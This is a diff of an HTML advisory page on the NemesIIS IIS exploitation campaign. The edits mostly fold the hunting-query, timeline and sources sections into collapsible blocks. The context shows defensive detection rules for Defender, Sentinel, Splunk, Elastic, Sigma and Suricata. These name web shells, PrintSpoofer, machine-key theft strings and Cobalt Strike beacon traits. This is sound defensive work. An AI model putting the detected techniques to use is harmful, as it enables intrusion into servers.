     <p>Kevin Beaumont publishes <a href="https://github.com/GossiTheDog/ThreatHunting/blob/master/AdvancedHuntingQueries/NemesIIS.ahq">broader IIS queries</a> that don't depend on any one campaign's indicators: new DLLs the worker loads, web shells written under <code>\inetpub\</code>, and the worker connecting to the internet. Run those too. Ours match the published behaviour. Shells, PowerShell and discovery tools started by the IIS worker, labelled with the variant they match:</p>
     <pre class="code"><code>DeviceProcessEvents
 | where Timestamp &gt; datetime(2026-12-08)
@@ -894,7 +951,16 @@ AlertInfo
 | project Timestamp, DeviceName, ActionType, FolderPath, InitiatingProcessFileName, InitiatingProcessCommandLine
 | order by Timestamp asc</code></pre>
 
-    <h3 id="hunt-sentinel">Microsoft Sentinel (IIS logs, KQL)</h3>
+      </div>
+
+    </details>
+
+
+    <details class="fold">
+
+      <summary><h3 id="hunt-sentinel">Microsoft Sentinel (IIS logs, KQL)</h3></summary>
+
+      <div class="fold-body">
     <p>For IIS logs collected into the <code>W3CIISLog</code> table. The process queries above also work in Sentinel if Defender XDR data is connected.</p>
     <pre class="code"><code>W3CIISLog
 | where TimeGenerated &gt; datetime(2026-12-08)
@@ -994,7 +1060,16 @@ W3CIISLog
 | order by TimeGenerated asc</code></pre>
     <p class="muted-note">For a more thorough request rule, OffSeq publishes <a href="https://github.com/offseq/nemesiis-check/tree/main/queries">KQL and SPL</a> that apply Microsoft's Azure WAF patterns to IIS logs, including how IIS mangles non-ASCII characters when it logs them. We read it; we haven't tested it.</p>
 
-    <h3 id="hunt-splunk">Splunk (SPL)</h3>
+      </div>
+
+    </details>
+
+
+    <details class="fold">
+
+      <summary><h3 id="hunt-splunk">Splunk (SPL)</h3></summary>
+
+      <div class="fold-body">
     <p>Process starts from Sysmon (event 1) or Windows Security (event 4688, with command-line auditing on). Field names differ between add-ons, so the query tries the common ones:</p>
     <pre class="code"><code>index=* ((sourcetype="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=1)
     OR (sourcetype="XmlWinEventLog:Security" EventCode=4688)) earliest="12/08/2026:00:00:00"
@@ -1147,7 +1222,16 @@ W3CIISLog
 | stats count, values(sc_status) as statuses, min(_time) as first, max(_time) as last by host, s_sitename, c_ip, finding
 | convert ctime(first) ctime(last)</code></pre>
 
-    <h3 id="hunt-elastic">Elastic Security (EQL)</h3>
+      </div>
+
+    </details>
+
+
+    <details class="fold">
+
+      <summary><h3 id="hunt-elastic">Elastic Security (EQL)</h3></summary>
+
+      <div class="fold-body">
     <p>For Elastic Defend, or Sysmon and Winlogbeat data mapped to ECS. The IIS worker starting a shell or a discovery tool:</p>
     <pre class="code"><code>process where host.os.type == "windows" and event.type == "start" and
   process.parent.name : "w3wp.exe" and
@@ -1259,7 +1343,16 @@ W3CIISLog
                                        "*ValidationKeyInternal*", "*DecryptionKeyInternal*", "*artex-*", "*PrintSpoofer*",
                                        "*default_jsbg*", "*WinNetCacheSvc*", "*nw2.exe*", "*3024601841*")</code></pre>
 
-    <h3 id="hunt-sigma">Sigma (for everything else)</h3>
+      </div>
+
+    </details>
+
+
+    <details class="fold">
+
+      <summary><h3 id="hunt-sigma">Sigma (for everything else)</h3></summary>
+
+      <div class="fold-body">
     <p>Sigma rules convert to most SIEM and EDR query languages, including CrowdStrike, SentinelOne, QRadar and Chronicle, with <a href="https://github.com/SigmaHQ/sigma-cli">sigma-cli</a>. Eight rules, separated by <code>---</code>: process starts, command lines and payloads, network connections, the spooler pipe, PowerShell script blocks, web shell and persistence files, registry persistence, and the IIS worker compiling VB.NET source.</p>
     <pre class="code"><code>title: IIS Worker Process Starts a Shell or Discovery Tool (NemesIIS, CVE-2026-142748)
 id: 00b4f0e2-fcc1-4af4-8765-1d8000dae67e
@@ -1777,7 +1870,16 @@ falsepositives:
   - Sites written in VB.NET compile pages the same way, after a deployment or an application pool recycle. Baseline first.
 level: medium</code></pre>
 
-    <h3 id="hunt-suricata">Suricata (network sensors)</h3>
+      </div>
+
+    </details>
+
+
+    <details class="fold">
+
+      <summary><h3 id="hunt-suricata">Suricata (network sensors)</h3></summary>
+
+      <div class="fold-body">
     <p>From the beacon settings Rapid7 published: its user agent and paths, the cookie that carries its check-in data, and the parameter on its uploads. The fourth flags any connection to the range Bitdefender lists, the fifth and sixth cover the servers in Huntress's second update, the seventh to tenth cover the payload, miner and command servers Huntress and Field Effect have listed since, and the last three catch your own server answering an exploit check with Arctic Wolf's or Searchlight's marker headers. Those only work where the sensor sees decrypted traffic, behind a TLS-terminating load balancer for example. The Python implant gets its server's address from the Ethereum blockchain, so there's no fixed address to write a rule for. Rule 1000014 flags requests to your servers whose user agent names NemesIIS (Rapid7's list); 1000015 and 1000016 cover Field Effect's script relays. Local rule IDs: renumber them if they clash with yours.</p>
     <pre class="code"><code>alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS campaign Cobalt Strike beacon: Firefox 3.6 user agent and /Swagger/ path"; flow:established,to_server; http.user_agent; content:"rv:1.9.2) Gecko/20100115 Firefox/3.6"; http.uri; content:"/Swagger/"; startswith; content:"/ver2/"; distance:0; content:"/cloud/"; distance:0; reference:url,www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/; classtype:trojan-activity; sid:1000001; rev:1;)
 alert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"NemesIIS campaign Cobalt Strike beacon: check-in cookie"; flow:established,to_server; http.method; content:"GET"; http.cookie; content:"8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY="; classtype:trojan-activity; sid:1000002; rev:1;)
@@ -1825,8 +1927,21 @@ alert http $EXTERNAL_NET any -&gt; $HOME_NET any (msg:"NemesIIS web shell: reque
 alert http $EXTERNAL_NET any -&gt; $HOME_NET any (msg:"NemesIIS Sorry loader kit: Accept header of three characters and /* (Lupovis)"; flow:established,to_server; http.accept; pcre:"/^[A-Za-z0-9]{3}\/\*$/"; classtype:web-application-attack; sid:1000035; rev:1;)</code></pre>
     <p class="muted-note">Cobalt Strike changes all of these with a new profile, so they catch this campaign, not the tool. Corelight and VulnCheck publish rules for the exploit request itself; see <a href="#sources">Sources</a>.</p>
 
-    <h3 id="hunt-osquery">osquery (fleet-wide checks)</h3>
+      </div>
+
+    </details>
+
+
+    <details class="fold">
+
+      <summary><h3 id="hunt-osquery">osquery (fleet-wide checks)</h3></summary>
+
+      <div class="fold-body">
     <p>Bitdefender publishes two queries tagged "pure-osquery", so they run in any osquery deployment, not just its own: <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis/cve_2026_142748_nemesiis_vulnerable_iis_servers.sql">one lists IIS servers</a> whose System.Web.dll is older than the fixed build (it uses the same fixed builds as <a href="#patch">our table</a>, and flags Server 2012 and 2012 R2 as having no patch), and <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis/cve_2026_142748_nemesiis_webconfig_legacy_path_handling.sql">one finds <code>web.config</code> files</a> that leave legacy path handling on, using osquery's YARA support. We've read both; we haven't run them.</p>
+
+      </div>
+
+    </details>
   </section>
 
   <section id="scripts" class="article-sec" aria-labelledby="scripts-h">
@@ -1902,6 +2017,9 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
 
   <section id="timeline" class="article-sec" aria-labelledby="timeline-h">
     <h2 id="timeline-h">Timeline</h2>
+    <details class="fold">
+      <summary><span class="fold-label">Show the full timeline (28 entries)</span></summary>
+      <div class="fold-body">
     <ol class="timeline">
       <li><b>August 2026</b>: Kues reviews IIS with an earlier model and finds nothing worth reporting. <span class="kind" data-kind="verified">Searchlight</span></li>
       <li><b>Late November</b>: the loader later used in the mass campaign shows up on SQL Servers without IIS. <span class="kind" data-kind="verified">Bitdefender</span></li>
@@ -1932,6 +2050,8 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
       <li><b>12–14 Dec</b>: Lupovis watches the NEMGUARD crew close the hole behind it and leave a guard. <span class="kind" data-kind="verified">Lupovis</span></li>
       <li><b>14 Dec</b>: Field Effect's Update 10: commands in request headers, renamed output files and the <code>KH-END</code> marker. ESET reports the NemesIIS Autohunt worm. Lupovis describes an AI "CVE farm" and iis2bleed used inside networks. CISA says it is "aware of reporting regarding ARTEX activity". <span class="kind" data-kind="verified">all read</span></li>
     </ol>
+      </div>
+    </details>
     <h3 id="timeline-next">Deadlines</h3>
     <ol class="timeline future">
       <li data-kind="scheduled"><b>12 Dec</b>: CISA's deadline for federal agencies to fix NemesIIS. <span class="kind" data-kind="scheduled">passed</span></li>
@@ -1942,6 +2062,9 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
 
   <section id="sources" class="article-sec" aria-labelledby="sources-h">
     <h2 id="sources-h">Sources</h2>
+    <details class="fold">
+      <summary><span class="fold-label">Show all 54 sources</span></summary>
+      <div class="fold-body">
     <h3>Primary</h3>
     <ul class="sources">
       <li>Field Effect, 14 Dec 2026: Update 10 to <a href="https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748">"Mass exploitation of NemesIIS (CVE-2026-142748) against IIS servers"</a> (read in full)</li>
@@ -2005,6 +2128,8 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
       <li>CNN, 11 Dec 2026, updated 12 Dec: <a href="https://www.cnn.com/2026/12/11/politics/chinese-speaking-hackers-ai-breach-80-us-government-websites">"Chinese-speaking hackers used AI to breach 80 different US government websites in hours, researchers say"</a> (read in full; CISA's statement)</li>
       <li>Help Net Security, 9 Dec 2026: <a href="https://www.helpnetsecurity.com/2026/12/09/nemesiis-cve-2026-142748-december-2026-patch-tuesday/">"Microsoft fixes NemesIIS, a one-request RCE hitting IIS, SharePoint and Exchange"</a> (read in full; Beaumont's advice)</li>
     </ul>
+      </div>
+    </details>
   </section>
 
   <section class="article-sec related" aria-labelledby="related-h">
@@ -2026,6 +2151,6 @@ Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
     <p><a href="../../feed.xml">RSS feed</a> · Fonts: Chakra Petch and JetBrains Mono (SIL Open Font License).</p>
   </div>
 </footer>
-<script src="app.js"></script>
+<script src="app.js?v=2026-12-15"></script>
 </body>
 </html>
